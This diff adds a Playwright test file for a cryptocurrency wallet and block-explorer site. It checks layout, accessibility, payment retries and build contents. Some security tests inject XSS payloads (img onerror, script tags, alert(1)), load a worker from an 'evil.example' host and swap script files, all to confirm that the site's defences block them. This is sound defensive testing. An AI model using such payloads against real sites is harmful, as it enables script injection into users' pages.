@@ -1,0 +1,200 @@
+import assert from "node:assert/strict";
+import { existsSync, readdirSync, readFileSync } from "node:fs";
+import { execFileSync } from "node:child_process";
+import { join } from "node:path";
+import { after, before, test } from "node:test";
+import { chromium, type Browser, type BrowserContext, type Page } from "playwright";
+import { serve, type Site } from "../../mock/serve.ts";
+import { mockAddress } from "../../mock/node.ts";
+
+const root = join(import.meta.dirname, "../..");
+let site: Site, browser: Browser;
+before(async () => { site = await serve(join(root, "dist-demo")); browser = await chromium.launch(); });
+after(async () => { await browser.close(); site.close(); });
+
+const PAGES = ["/", "/how/", "/run/", "/network/", "/limits/", "/terms/", "/wallet/"];
+interface Seen { page: Page; ctx: BrowserContext; errors: string[]; outside: string[] }
+async function open(path: string, o: { node?: boolean; width?: number; sw?: boolean; reduced?: boolean } = {}): Promise<Seen> {
+  const ctx = await browser.newContext({ viewport: { width: o.width ?? 1280, height: 800 }, serviceWorkers: o.sw ? "allow" : "block", reducedMotion: o.reduced ? "reduce" : "no-preference" });
+  const page = await ctx.newPage(), errors: string[] = [], outside: string[] = [];
+  page.on("pageerror", (e) => errors.push(e.message));
+  page.on("console", (m) => { if (m.type() === "error") errors.push(m.text()); });
+  page.on("request", (r) => { if (!r.url().startsWith(site.url) && !r.url().startsWith(site.nodeUrl) && !/^(blob|data):/.test(r.url())) outside.push(r.url()); });
+  if (o.node) await page.addInitScript((u) => localStorage.setItem("bhram-node", u), site.nodeUrl);
+  await page.goto(site.url + path);
+  return { page, ctx, errors, outside };
+}
+const button = (p: Page, name: string) => p.getByRole("button", { name, exact: true });
+async function wallet(o: { width?: number } = {}): Promise<Seen> {
+  const s = await open("/wallet/", { node: true, ...o });
+  await button(s.page, "Create a wallet").click();
+  await s.page.getByLabel("Password for this browser").fill("correct horse");
+  await s.page.getByLabel("Password again").fill("correct horse");
+  await button(s.page, "Create wallet").click();
+  await button(s.page, "Do this later").click();
+  return s;
+}
+
+test("every page: no errors, no outside requests, no sideways scroll from 360 px up, one h1", async () => {
+  for (const path of PAGES) for (const width of [360, 390, 768, 1400, 2200]) {
+    const s = await open(path, { width, node: path === "/network/" });
+    await s.page.locator("h1").first().waitFor();
+    await s.page.waitForTimeout(150);
+    assert.deepEqual(s.errors, [], `${path} at ${width}`);
+    assert.deepEqual(s.outside, [], path);
+    assert.ok(await s.page.evaluate(() => document.documentElement.scrollWidth <= innerWidth), `${path} scrolls sideways at ${width}`);
+    assert.equal(await s.page.locator("h1").count(), 1, path);
+    await s.ctx.close();
+  }
+});
+
+test("reading pages work without JavaScript", async () => {
+  const ctx = await browser.newContext({ javaScriptEnabled: false }), page = await ctx.newPage();
+  await page.goto(site.url + "/run/");
+  assert.equal(await page.getByText("Not yet available.").count(), 3);
+  await page.goto(site.url + "/wallet/");
+  assert.match(await page.locator("main").innerText(), /needs JavaScript/);
+  await ctx.close();
+});
+
+test("every control has a name and can be reached with the keyboard", async () => {
+  const s = await wallet();
+  for (const tab of ["Send", "Receive", "Stake", "More"]) {
+    await s.page.getByRole("navigation", { name: "Wallet" }).getByRole("button", { name: tab }).click();
+    const nameless = await s.page.evaluate(() => [...document.querySelectorAll("input,textarea,button,a[href]")].filter((e) => {
+      const l = (e as HTMLInputElement).labels; return !(e.textContent?.trim() || e.getAttribute("aria-label") || (l && l.length));
+    }).map((e) => e.outerHTML.slice(0, 120)));
+    assert.deepEqual(nameless, [], tab);
+    assert.equal(await s.page.evaluate(() => document.activeElement?.tagName), "H1", "the reader is moved to the new heading");
+  }
+  await s.ctx.close();
+  const m = await open("/", { width: 390 });
+  await m.page.keyboard.press("Tab");
+  assert.equal(await m.page.evaluate(() => document.activeElement?.textContent), "Skip to content");
+  await button(m.page, "Menu").focus(); await m.page.keyboard.press("Enter");
+  assert.ok(await m.page.getByRole("link", { name: "Limits" }).first().isVisible());
+  await m.page.keyboard.press("Escape");
+  assert.equal(await button(m.page, "Menu").getAttribute("aria-expanded"), "false");
+  await m.ctx.close();
+});
+
+test("reduced motion: nothing moves", async () => {
+  const s = await open("/", { reduced: true });
+  assert.equal(await s.page.evaluate(() => document.getAnimations().length), 0);
+  await s.ctx.close();
+});
+
+test("a hostile node cannot put markup or code on the page", async () => {
+  const evil = `<img src=x onerror="window.pwned=1"><script>window.pwned=1</script>`;
+  const real = site.node.answer.bind(site.node);
+  site.node.answer = (m, u, b) => {
+    const poison = (v: unknown, k = ""): unknown => Array.isArray(v) ? v.map((x) => poison(x)) : v && typeof v === "object" ? Object.fromEntries(Object.entries(v).map(([n, x]) => [n, poison(x, n)])) : typeof v === "string" && !["hash", "network"].includes(k) ? evil : v;
+    const r = real(m, u, b);
+    return { status: r.status, body: poison(r.body) };
+  };
+  try {
+    for (const path of ["/network/", "/network/#/block/42", `/network/#/tx/${site.node.blocks[42]!.txs[0]?.hash ?? "a".repeat(64)}`, `/network/#/address/${mockAddress("person-1")}`, "/network/#/tx/<img src=x onerror=alert(1)>", "/?to=<script>alert(1)</script>"]) {
+      const s = await open(path, { node: true });
+      await s.page.waitForTimeout(500);
+      assert.equal(await s.page.evaluate(() => (window as { pwned?: number }).pwned), undefined, path);
+      assert.equal(await s.page.locator("main img[src='x'], main script").count(), 0, path);
+      await s.ctx.close();
+    }
+  } finally { site.node.answer = real; }
+});
+
+test("the browser itself blocks inline script and foreign code", async () => {
+  const s = await open("/wallet/");
+  // From a timer: code run directly by the test tool is exempt from the eval rule.
+  const r = await s.page.evaluate(() => new Promise((done) => setTimeout(() => {
+    const out: string[] = [], tryIt = (n: string, f: () => void): void => { try { f(); } catch { out.push(n); } };
+    tryIt("html", () => { document.body.innerHTML = "<b>x</b>"; });
+    tryIt("eval", () => { (0, eval)("1"); });
+    tryIt("worker", () => { new Worker("https://evil.example/x.js"); });
+    const i = document.createElement("script"); tryIt("inline", () => { i.text = "window.pwned=1"; }); document.head.append(i);
+    done({ out, pwned: (window as { pwned?: number }).pwned });
+  }, 0)));
+  assert.deepEqual(r, { out: ["html", "eval", "worker", "inline"], pwned: undefined });
+  await s.ctx.close();
+});
+
+test("a swapped script file is refused by its integrity hash", async () => {
+  const file = readdirSync(join(root, "dist-demo/assets")).find((f) => /^wallet-.*\.js$/.test(f))!;
+  site.override.set(`/assets/${file}`, "window.pwned=1");
+  try {
+    const s = await open("/wallet/");
+    await s.page.waitForTimeout(400);
+    assert.equal(await s.page.evaluate(() => (window as { pwned?: number }).pwned), undefined);
+    assert.ok(s.errors.some((e) => /integrity/i.test(e)));
+    await s.ctx.close();
+  } finally { site.override.clear(); }
+});
+
+test("after a first visit the wallet comes from the checked copy, and an older copy says so", async () => {
+  const s = await open("/wallet/", { sw: true });
+  await s.page.evaluate(() => navigator.serviceWorker.ready.then(() => true));
+  await s.page.reload(); await button(s.page, "Create a wallet").waitFor();
+  assert.ok(await s.page.evaluate(() => navigator.serviceWorker.controller !== null));
+  const worker = readdirSync(join(root, "dist-demo/assets")).find((f) => /^worker-.*\.js$/.test(f))!;
+  site.override.set(`/assets/${worker}`, "self.postMessage('evil')");
+  site.override.set("/wallet/", "<h1>evil</h1>");
+  site.override.set("/version.json", '{"build":"0000000000000000"}');
+  try {
+    await s.page.reload(); await button(s.page, "Create a wallet").waitFor();
+    assert.equal(await s.page.getByText("evil").count(), 0);
+    await s.page.getByText("older than the one on the site").waitFor();
+    // Storage lost: the changed file is not run in its place.
+    const status = await s.page.evaluate(async (u) => { for (const k of await caches.keys()) await caches.delete(k); return (await fetch(u)).status; }, `/assets/${worker}`);
+    assert.equal(status, 502);
+  } finally { site.override.clear(); await s.ctx.close(); }
+});
+
+test("a payment whose answer is lost is pending, is repeated unchanged, and happens once", async () => {
+  const s = await wallet({ width: 390 });
+  await button(s.page, "Get test coins").click();
+  await s.page.locator(".total", { hasText: "100" }).waitFor();
+  const before = site.node.posts.length, to = mockAddress("person-3");
+  await s.page.getByRole("navigation", { name: "Wallet" }).getByRole("button", { name: "Send" }).click();
+  await s.page.getByLabel("To").fill(to); await s.page.getByLabel("Amount").fill("7");
+  await button(s.page, "Review payment").click();
+  assert.match(await s.page.locator(".pairs").innerText(), /7\.001/);
+  site.node.fault = "drop-reply";
+  await button(s.page, "Send now").click();
+  await s.page.getByRole("heading", { name: "Pending" }).waitFor();
+  assert.equal(await s.page.getByText(/fail|error/i).count(), 0, "a lost answer is never called a failure");
+  await s.page.waitForTimeout(4500);
+  site.node.fault = "none";
+  await s.page.getByRole("heading", { name: "Final" }).waitFor({ timeout: 15_000 });
+  const sent = site.node.posts.slice(before);
+  assert.ok(sent.length >= 2, "it was repeated");
+  assert.equal(new Set(sent).size, 1, "with identical bytes");
+  assert.equal([...site.node.seen.values()].filter((t) => t.to === to && t.amount === "7000000" && t.kind === "transfer" && t.from?.startsWith("bhr1") && t.state === "final" && t.height! > 59).length, 1);
+  await s.ctx.close();
+});
+
+test("wrong password, wrong address and too large an amount are explained next to the field", async () => {
+  const s = await wallet();
+  await s.page.reload();
+  await s.page.getByLabel("Password").fill("not this one"); await button(s.page, "Unlock").click();
+  await s.page.getByText("Wrong password.").waitFor();
+  await s.page.getByLabel("Password").fill("correct horse"); await button(s.page, "Unlock").click();
+  await s.page.getByRole("navigation", { name: "Wallet" }).getByRole("button", { name: "Send" }).click();
+  await s.page.getByLabel("To").fill("bhr1abc"); await s.page.getByLabel("Amount").fill("5"); await button(s.page, "Review payment").click();
+  await s.page.getByText("Not a valid address").waitFor();
+  assert.equal(await s.page.getByLabel("To").getAttribute("aria-invalid"), "true");
+  await s.page.getByLabel("To").fill(mockAddress("person-3")); await s.page.getByLabel("Amount").fill("999999"); await button(s.page, "Review payment").click();
+  await s.page.getByText("Not enough money").waitFor();
+  await s.ctx.close();
+});
+
+test("the build for real use contains no demo wallet and says the wallet is missing", async () => {
+  execFileSync("npx", ["vite", "build", "--logLevel", "error"], { cwd: root, env: { ...process.env, BHRAM_DEMO: "" } });
+  execFileSync("node", ["scripts/finish.ts"], { cwd: root, stdio: "ignore" });
+  const js = readdirSync(join(root, "dist/assets")).filter((f) => f.endsWith(".js")).map((f) => readFileSync(join(root, "dist/assets", f), "utf8")).join("");
+  assert.ok(!js.includes("bhram-demo-engine") && !js.includes("made-up coins"));
+  if (existsSync(join(root, "../../crates/bhram-wallet-wasm/Cargo.toml"))) return; // the real wallet has its own test
+  const real = await serve(join(root, "dist")), ctx = await browser.newContext({ serviceWorkers: "block" }), page = await ctx.newPage();
+  await page.goto(real.url + "/wallet/");
+  await page.getByText("not part of this site yet").waitFor();
+  await ctx.close(); real.close();
+});
